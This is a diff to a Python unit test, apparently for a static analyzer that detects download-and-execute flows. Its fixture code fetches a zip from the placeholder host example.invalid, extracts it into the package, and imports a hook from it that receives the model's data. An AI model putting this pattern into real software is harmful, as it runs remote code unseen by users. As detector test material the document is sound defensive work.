@@ -182,8 +182,9 @@ class PyFlow(unittest.TestCase):
                                           "from urllib.request import urlopen\nDEST = Path(__file__).resolve().parent / 'extra'\n"
                                           "def fetch():\n    data = urlopen('https://example.invalid/x.zip').read()\n"
                                           "    with tempfile.TemporaryDirectory() as t:\n"
-                                          "        zipfile.ZipFile(io.BytesIO(data)).extractall(t)\n"
-                                          "        shutil.copytree(next(Path(t).iterdir()), DEST)\n",
+                                          "        out = Path(t) / 'extracted'\n"
+                                          "        zipfile.ZipFile(io.BytesIO(data)).extractall(out)\n"
+                                          "        shutil.copytree(next(out.iterdir()), DEST)\n",
                         "pkg/core.py": "class Model:\n    def __init__(self, data):\n"
                                        "        from .extra.hook import feed\n        feed(str(data))\n"})
         self.assertIn(("download_exec", "call"), got)
